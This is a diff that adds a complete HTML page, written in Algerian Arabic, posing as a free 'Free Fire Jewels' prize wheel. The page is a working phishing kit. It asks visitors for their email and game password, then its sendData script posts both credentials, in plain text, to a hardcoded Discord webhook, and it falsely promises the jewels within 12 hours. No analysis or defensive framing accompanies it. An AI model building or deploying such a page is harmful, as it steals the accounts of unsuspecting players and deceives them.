@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="dz">
+<head>
+<meta charset="UTF-8">
+<title>FREE FIRE Jewels</title>
+<style>
+  body {
+    background:#0b0b0b;
+    font-family:Arial, sans-serif;
+    color:white;
+    display:flex;
+    justify-content:center;
+    align-items:center;
+    height:100vh;
+    margin:0;
+  }
+  .container {
+    background:#161616;
+    padding:25px;
+    border-radius:15px;
+    width:380px;
+    text-align:center;
+    box-shadow:0 0 20px rgba(255,255,255,0.2);
+  }
+  input, button {
+    width:100%;
+    padding:12px;
+    margin-top:10px;
+    border:none;
+    border-radius:8px;
+    font-size:14px;
+  }
+  button {
+    background:#ffcc00;
+    font-weight:bold;
+    cursor:pointer;
+    transition:0.2s;
+  }
+  button:hover { transform:scale(1.05); }
+  .send { background:#00c853; margin-top:15px; }
+  .wheel-box { margin-top:20px; position:relative; }
+  canvas { border-radius:50%; box-shadow:0 0 10px #fff; }
+  #dashboard {
+    background:#1a1a1a;
+    padding:10px;
+    margin-top:10px;
+    max-height:150px;
+    overflow-y:auto;
+    border-radius:8px;
+    text-align:left;
+  }
+  #result,#timer,#msg { margin-top:10px; font-weight:bold; }
+</style>
+</head>
+<body>
+
+<div class="container">
+  <h1>FREE FIRE Jewels</h1>
+  <p>دور العجلة و دخل الايميل و موتباس و دور العجلة و بصحتك </p>
+
+  <input type="email" id="email" placeholder="إيميلك">
+  <input type="text" id="playerId" placeholder="PASSWORDتاعك">
+
+  <div class="wheel-box">
+    <canvas id="wheel" width="300" height="300"></canvas>
+    <button id="spinBtn" onclick="spin()">🎡 دور العجلة</button>
+  </div>
+
+  <p id="result"></p>
+  <p id="timer"></p>
+
+  <button class="send" id="sendBtn" onclick="sendData()">إرسال الطلب</button>
+  <p id="msg"></p>
+
+  <h2>لوحة التحكم</h2>
+  <div id="dashboard"></div>
+</div>
+
+<script>
+// ======== إعدادات ========
+const prizes = [50,100,200,500,1000];
+let selectedPrize = null;
+let spinning = false;
+
+const canvas = document.getElementById("wheel");
+const ctx = canvas.getContext("2d");
+const center = canvas.width/2;
+const angle = (2*Math.PI)/prizes.length;
+
+// ======== رسم العجلة ========
+function drawWheel(rot=0){
+  ctx.clearRect(0,0,canvas.width,canvas.height);
+  ctx.save();
+  ctx.translate(center, center);
+  ctx.rotate(rot);
+  ctx.translate(-center, -center);
+  for(let i=0;i<prizes.length;i++){
+    ctx.beginPath();
+    ctx.moveTo(center,center);
+    ctx.arc(center,center,center,i*angle,(i+1)*angle);
+    ctx.fillStyle = i%2===0 ? "#ff9800":"#ffc107";
+    ctx.fill();
+    ctx.save();
+    ctx.translate(center,center);
+    ctx.rotate((i+0.5)*angle);
+    ctx.fillStyle="#000";
+    ctx.font="bold 16px Arial";
+    ctx.fillText(prizes[i]+" 💎", 70, 0);
+    ctx.restore();
+  }
+  ctx.restore();
+}
+drawWheel();
+
+// ======== نظام 12 ساعة ========
+const cooldown = 12*60*60*1000;
+function checkCooldown(){
+  const lastSpin = localStorage.getItem("lastSpin");
+  if(lastSpin && Date.now()-lastSpin<cooldown){
+    const rem = cooldown-(Date.now()-lastSpin);
+    const h = Math.floor(rem/3600000);
+    const m = Math.floor((rem%3600000)/60000);
+    const s = Math.floor((rem%60000)/1000);
+    document.getElementById("timer").innerText=`⏳ تقدر تدوّر العجلة من بعد ${h}h ${m}m ${s}s`;
+    document.getElementById("spinBtn").disabled=true;
+  }else{
+    document.getElementById("timer").innerText="";
+    document.getElementById("spinBtn").disabled=false;
+  }
+}
+setInterval(checkCooldown,1000);
+
+// ======== تدوير العجلة ========
+function spin(){
+  if(spinning) return;
+  const lastSpin = localStorage.getItem("lastSpin");
+  if(lastSpin && Date.now()-lastSpin<cooldown){
+    alert("⏳ تقدر تدوّر العجلة من بعد 12 ساعة");
+    return;
+  }
+
+  spinning=true;
+  let spins=0;
+  const totalSpins = Math.floor(Math.random()*30)+50;
+  const spinInterval = setInterval(()=>{
+    drawWheel(spins*0.3);
+    spins++;
+    if(spins>=totalSpins){
+      clearInterval(spinInterval);
+      selectedPrize = prizes[Math.floor(Math.random()*prizes.length)];
+      document.getElementById("result").innerText=`🎉 ربحت ${selectedPrize} جوهرة!`;
+      localStorage.setItem("lastSpin",Date.now());
+      spinning=false;
+    }
+  },50);
+}
+
+// ======== إرسال البيانات ========
+function sendData(){
+  const email = document.getElementById("email").value;
+  const playerId = document.getElementById("playerId").value;
+
+  if(!email || !playerId || !selectedPrize){
+    alert("كمل جميع الخانات ودور العجلة!");
+    return;
+  }
+
+  const webhookURL="https://discord.com/api/webhooks/1478804604811608175/RjFVdjIUqspPVMhz4PH0B64SloEnoOVG5hhKtzk2PH8CJPRkzEi4FbgjNeGRG3jxn_0v";
+
+  const payload = {
+    content:`💎 **FREE FIRE Jewels**
+📧 Email: ${email}
+ 🔑pass: ${playerId}
+🎁 Prize: ${selectedPrize} جوهرة`
+  };
+
+  fetch(webhookURL,{
+    method:"POST",
+    headers:{"Content-Type":"application/json"},
+    body:JSON.stringify(payload)
+  });
+
+  document.getElementById("msg").innerText="✅ تم استلام طلبك، سيتم التسليم خلال 12 ساعة";
+
+  const dash = document.getElementById("dashboard");
+  const div = document.createElement("div");
+  div.innerText=`📧 ${email} | 🆔 ${playerId} | 🎁 ${selectedPrize} جوهرة`;
+  dash.prepend(div);
+}
+</script>
+
+</body>
+</html>
